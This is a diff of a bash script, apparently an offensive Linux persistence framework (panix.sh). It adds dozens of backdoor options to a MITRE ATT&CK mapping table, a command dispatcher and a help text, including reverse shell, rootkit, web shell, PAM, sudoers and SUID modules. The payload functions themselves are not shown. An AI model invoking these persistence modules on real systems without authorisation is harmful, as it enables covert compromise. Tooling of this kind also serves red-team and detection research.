 		"--ld-preload" "Hijack Execution Flow" "T1574" "Dynamic Linker Hijacking" "T1574.006" "https://attack.mitre.org/techniques/T1574/006" \
+		"--less" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--lkm" "Boot or Logon Autostart Execution" "T1547" "Kernel Modules and Extensions" "T1547.006" "https://attack.mitre.org/techniques/T1547/006" \
-		"--malicious-container" "Escape to Host" "T1610" "N/A" "N/A" "https://attack.mitre.org/techniques/T1610" \
+		"--logrotate" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--malicious-container" "Deploy Container" "T1610" "N/A" "N/A" "https://attack.mitre.org/techniques/T1610" \
+		"--mail" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--modprobe" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--modprobe-sysctl" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--malicious-package" "Event Triggered Execution" "T1546" "Installer Packages" "T1546.016" "https://attack.mitre.org/techniques/T1546/016" \
 		"--motd" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
+		"--needrestart" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--network-manager" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--nss" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--package-manager" "Event Triggered Execution" "T1546" "Installer Packages" "T1546.016" "https://attack.mitre.org/techniques/T1546/016" \
 		"--pam" "Modify Authentication Process" "T1556" "Pluggable Authentication Modules" "T1556.003" "https://attack.mitre.org/techniques/T1556/003" \
 		"--passwd-user" "Account Manipulation" "T1098" "N/A" "N/A" "https://attack.mitre.org/techniques/T1098" \
 		"--password-change" "Account Manipulation" "T1098" "N/A" "N/A" "https://attack.mitre.org/techniques/T1098" \
-		"--polkit" "Modify Authentication Process" "T1556" "N/A" "N/A" "https://attack.mitre.org/techniques/T1556/" \
+		"--polkit" "Abuse Elevation Control Mechanism" "T1548" "N/A" "N/A" "https://attack.mitre.org/techniques/T1548" \
+		"--python-pth" "Event Triggered Execution" "T1546" "Python Startup Hooks" "T1546.018" "https://attack.mitre.org/techniques/T1546/018" \
 		"--rc-local" "Boot or Logon Initialization Scripts" "T1037" "RC Scripts" "T1037.004" "https://attack.mitre.org/techniques/T1037/004" \
 		"--reverse-shell" "Command and Scripting Interpreter" "T1059" "Unix Shell" "T1059.004" "https://attack.mitre.org/techniques/T1059/004" \
 		"--rootkit" "Rootkit" "T1014" "N/A" "N/A" "https://attack.mitre.org/techniques/T1014" \
+		"--rsyslog" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--shadow-suid" "Abuse Elevation Control Mechanism" "T1548" "Setuid and Setgid" "T1548.001" "https://attack.mitre.org/techniques/T1548/001" \
+		"--share" "Boot or Logon Initialization Scripts" "T1037" "N/A" "N/A" "https://attack.mitre.org/techniques/T1037" \
 		"--shell-profile" "Event Triggered Execution" "T1546" "Unix Shell Configuration Modification" "T1546.004" "https://attack.mitre.org/techniques/T1546/004" \
+		"--skel" "Event Triggered Execution" "T1546" "Unix Shell Configuration Modification" "T1546.004" "https://attack.mitre.org/techniques/T1546/004" \
+		"--snmp" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--ssh-key" "Account Manipulation" "T1098" "SSH Authorized Keys" "T1098.004" "https://attack.mitre.org/techniques/T1098/004" \
+		"--ssh-config" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--sshd-opts" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--sshrc" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--sudo-plugin" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--sudoers" "Abuse Elevation Control Mechanism" "T1548" "Sudo and Sudo Caching" "T1548.003" "https://attack.mitre.org/techniques/T1548/003" \
 		"--suid" "Abuse Elevation Control Mechanism" "T1548" "Setuid and Setgid" "T1548.001" "https://attack.mitre.org/techniques/T1548/001" \
 		"--system-binary" "Compromise Host Software Binary" "T1554" "N/A" "N/A" "https://attack.mitre.org/techniques/T1554" \
-		"--systemd" "Create or Modify System Process" "T1543" "Systemd Service" "T1543.002" "https://attack.mitre.org/techniques/T1543/002" \
+		"--system-sleep" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--systemd" "Scheduled Task/Job" "T1053" "Systemd Timers" "T1053.006" "https://attack.mitre.org/techniques/T1053/006" \
+		"--systemd-dropin" "Create or Modify System Process" "T1543" "Systemd Service" "T1543.002" "https://attack.mitre.org/techniques/T1543/002" \
+		"--systemd-path" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--systemd-shutdown" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--systemd-socket" "Create or Modify System Process" "T1543" "Systemd Service" "T1543.002" "https://attack.mitre.org/techniques/T1543/002" \
+		"--tcp-wrappers" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--tmux" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--tmpfiles" "Event Triggered Execution" "T1546" "Unix Shell Configuration Modification" "T1546.004" "https://attack.mitre.org/techniques/T1546/004" \
 		"--udev" "Event Triggered Execution" "T1546" "Udev Rules" "T1546.017" "https://attack.mitre.org/techniques/T1546/017" \
+		"--user-env-generator" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
+		"--vim-plugin" "Event Triggered Execution" "T1546" "N/A" "N/A" "https://attack.mitre.org/techniques/T1546" \
 		"--web-shell" "Server Software Component" "T1505" "Web Shell" "T1505.003" "https://attack.mitre.org/techniques/T1505/003" \
-		"--xdg" "Boot or Logon Autostart Execution" "T1547" "XDG Autostart Entries" "T1547.013" "https://attack.mitre.org/techniques/T1547/013"
+		"--xdg" "Boot or Logon Autostart Execution" "T1547" "XDG Autostart Entries" "T1547.013" "https://attack.mitre.org/techniques/T1547/013" \
 	
 	echo -e "\n\033[1;32mLegend:\033[0m"
 	echo "Technique: High-level MITRE ATT&CK technique."
@@ -9072,16 +32133,6 @@ display_mitre_matrix() {
 }
 
 # Main script logic
-# Only source modules dynamically if the script is executed directly
-if [[ "${BASH_SOURCE[0]}" == "${0}" ]]; then
-	MODULES_DIR="$(dirname "${BASH_SOURCE[0]}")/modules"
-	for module in "$MODULES_DIR"/*.sh; do
-		if [[ -f $module ]]; then
-			source "$module"
-		fi
-	done
-fi
-
 main() {
 	local QUIET=0
 
@@ -9115,9 +32166,44 @@ main() {
 				display_mitre_matrix
 				exit
 				;;
+			--alternatives )
+				shift
+				setup_alternatives "$@"
+				exit
+				;;
+		--bash-completion )
+			shift
+			setup_bash_completion "$@"
+			exit
+			;;
+		--bash-env )
+			shift
+			setup_bash_env "$@"
+			exit
+			;;
+			--auto-completion )
+				shift
+				setup_auto_completion "$@"
+				exit
+				;;
 			--at )
 				shift
 				setup_at "$@"
+				exit
+				;;
+			--audit )
+				shift
+				setup_audit "$@"
+				exit
+				;;
+			--acpi )
+				shift
+				setup_acpi "$@"
+				exit
+				;;
+			--adduser-hook )
+				shift
+				setup_adduser_hook "$@"
 				exit
 				;;
 			--authorized-keys )
@@ -9140,6 +32226,11 @@ main() {
 				setup_bind_shell "$@"
 				exit
 				;;
+			--ca-cert )
+				shift
+				setup_ca_cert_hook "$@"
+				exit
+				;;
 			--cap )
 				shift
 				setup_cap_backdoor "$@"
@@ -9150,14 +32241,49 @@ main() {
 				setup_create_new_user "$@"
 				exit
 				;;
-			--cron )
+		--core-pattern )
+			shift
+			setup_core_pattern "$@"
+			exit
+			;;
+		--cron )
+			shift
+			setup_cron "$@"
+			exit
+			;;
+		--cups )
+			shift
+			setup_cups "$@"
+			exit
+			;;
+		--dbus )
+			shift
+			setup_dbus "$@"
+			exit
+			;;
+		--dhcp )
+			shift
+			setup_dhcp "$@"
+			exit
+			;;
+		--dpkg-hooks )
+			shift
+			setup_dpkg_hooks "$@"
+			exit
+			;;
+		--ebpf )
 				shift
-				setup_cron "$@"
+				setup_ebpf "$@"
 				exit
 				;;
-			--dbus )
+		--fail2ban )
+			shift
+			setup_fail2ban "$@"
+			exit
+			;;
+			--fstab )
 				shift
-				setup_dbus "$@"
+				setup_fstab "$@"
 				exit
 				;;
 			--generator )
@@ -9170,9 +32296,29 @@ main() {
 				setup_git_persistence "$@"
 				exit
 				;;
+			--gdb )
+				shift
+				setup_gdb "$@"
+				exit
+				;;
+			--graphical-session )
+				shift
+				setup_graphical_session "$@"
+				exit
+				;;
 			--grub )
 				shift
 				setup_grub "$@"
+				exit
+				;;
+			--hwcaps )
+				shift
+				setup_hwcaps "$@"
+				exit
+				;;
+			--ifupdown )
+				shift
+				setup_ifupdown "$@"
 				exit
 				;;
 			--initd )
@@ -9180,9 +32326,29 @@ main() {
 				setup_initd_backdoor "$@"
 				exit
 				;;
+			--kernel-hook )
+				shift
+				setup_kernel_hook "$@"
+				exit
+				;;
+			--inputrc )
+				shift
+				setup_inputrc "$@"
+				exit
+				;;
 			--initramfs )
 				shift
 				setup_initramfs "$@"
+				exit
+				;;
+			--inetd )
+				shift
+				setup_inetd "$@"
+				exit
+				;;
+			--ld-audit )
+				shift
+				setup_ld_audit "$@"
 				exit
 				;;
 			--ld-preload )
@@ -9190,9 +32356,29 @@ main() {
 				setup_ld_preload_backdoor "$@"
 				exit
 				;;
+			--less )
+				shift
+				setup_less "$@"
+				exit
+				;;
 			--lkm )
 				shift
 				setup_lkm_backdoor "$@"
+				exit
+				;;
+			--logrotate )
+				shift
+				setup_logrotate "$@"
+				exit
+				;;
+			--modprobe )
+				shift
+				setup_modprobe "$@"
+				exit
+				;;
+			--modprobe-sysctl )
+				shift
+				setup_modprobe_sysctl "$@"
 				exit
 				;;
 			--malicious-container )
@@ -9205,14 +32391,29 @@ main() {
 				setup_malicious_package "$@"
 				exit
 				;;
+			--mail )
+				shift
+				setup_mail "$@"
+				exit
+				;;
 			--motd )
 				shift
 				setup_motd_backdoor "$@"
 				exit
 				;;
-			--network-manager )
+		--needrestart )
+			shift
+			setup_needrestart "$@"
+			exit
+			;;
+		--network-manager )
+			shift
+			setup_network_manager "$@"
+			exit
+			;;
+		--nss )
 				shift
-				setup_network_manager "$@"
+				setup_nss "$@"
 				exit
 				;;
 			--package-manager )
@@ -9240,6 +32441,11 @@ main() {
 				setup_polkit "$@"
 				exit
 				;;
+			--python-pth )
+				shift
+				setup_python_pth "$@"
+				exit
+				;;
 			--rc-local )
 				shift
 				setup_rc_local_backdoor "$@"
@@ -9248,6 +32454,11 @@ main() {
 			--reverse-shell )
 				shift
 				setup_reverse_shell "$@"
+				exit
+				;;
+			--rsyslog )
+				shift
+				setup_rsyslog "$@"
 				exit
 				;;
 			--rootkit )
@@ -9260,9 +32471,49 @@ main() {
 				setup_shell_profile "$@"
 				exit
 				;;
+			--skel )
+				shift
+				setup_skel "$@"
+				exit
+				;;
+			--snmp )
+				shift
+				setup_snmp "$@"
+				exit
+				;;
+			--shadow-suid )
+				shift
+				setup_shadow_suid "$@"
+				exit
+				;;
+			--share )
+				shift
+				setup_share "$@"
+				exit
+				;;
 			--ssh-key )
 				shift
 				setup_ssh_key "$@"
+				exit
+				;;
+			--ssh-config )
+				shift
+				setup_ssh_config "$@"
+				exit
+				;;
+			--sshd-opts )
+				shift
+				setup_sshd_opts "$@"
+				exit
+				;;
+			--sshrc )
+				shift
+				setup_sshrc "$@"
+				exit
+				;;
+			--sudo-plugin )
+				shift
+				setup_sudo_plugin "$@"
 				exit
 				;;
 			--sudoers )
@@ -9285,12 +32536,62 @@ main() {
 				setup_systemd "$@"
 				exit
 				;;
-			--udev )
+			--systemd-dropin )
 				shift
-				setup_udev "$@"
+				setup_systemd_dropin "$@"
 				exit
 				;;
-			--web-shell )
+			--systemd-path )
+				shift
+				setup_systemd_path "$@"
+				exit
+				;;
+		--system-sleep )
+			shift
+			setup_system_sleep "$@"
+			exit
+			;;
+		--systemd-shutdown )
+			shift
+			setup_systemd_shutdown "$@"
+			exit
+			;;
+		--systemd-socket )
+			shift
+			setup_systemd_socket "$@"
+			exit
+			;;
+		--tcp-wrappers )
+			shift
+			setup_tcp_wrappers "$@"
+			exit
+			;;
+		--tmux )
+			shift
+			setup_tmux "$@"
+			exit
+			;;
+		--tmpfiles )
+				shift
+				setup_tmpfiles "$@"
+				exit
+				;;
+		--udev )
+			shift
+			setup_udev "$@"
+			exit
+			;;
+		--user-env-generator )
+			shift
+			setup_user_env_generator "$@"
+			exit
+			;;
+		--vim-plugin )
+			shift
+			setup_vim_plugin "$@"
+			exit
+			;;
+		--web-shell )
 				shift
 				setup_web_shell "$@"
 				exit
@@ -9309,7 +32610,7 @@ main() {
 					echo "Example 2: ./panix.sh --revert all"
 					echo "Example 3: ./panix.sh --revert-all"
 					echo ""
-					echo "Modules: all, at, authorized-keys, backdoor-user, bind-shell, cap, create-user, cron, malicious-container, generator, git, initd, ld-preload, lkm, malicious-package, motd, package-manager, pam, passwd-user, password-change, rc-local, rootkit, shell-profile, ssh-key, sudoers, suid, system-binary, systemd, udev, xdg"
+					echo "Modules: all, acpi, adduser-hook, alternatives, at, audit, auto-completion, authorized-keys, backdoor-system-user, backdoor-user, bash-completion, bash-env, bind-shell, ca-cert, cap, core-pattern, create-user, cron, cups, dbus, dhcp, dpkg-hooks, ebpf, fail2ban, fstab, generator, gdb, git, graphical-session, grub, hwcaps, ifupdown, initd, initramfs, inputrc, inetd, kernel-hook, ld-audit, ld-preload, less, lkm, logrotate, mail, malicious-container, malicious-package, modprobe, modprobe-sysctl, motd, needrestart, network-manager, nss, package-manager, pam, passwd-user, password-change, polkit, python-pth, rc-local, reverse-shell, rootkit, rsyslog, shadow-suid, share, shell-profile, skel, snmp, ssh-config, ssh-key, sshd-opts, sshrc, sudo-plugin, sudoers, suid, system-binary, system-sleep, systemd, systemd-dropin, systemd-path, systemd-shutdown, systemd-socket, tcp-wrappers, tmux, tmpfiles, udev, user-env-generator, vim-plugin, web-shell, xdg"
 					echo ""
 					exit 1
 				fi
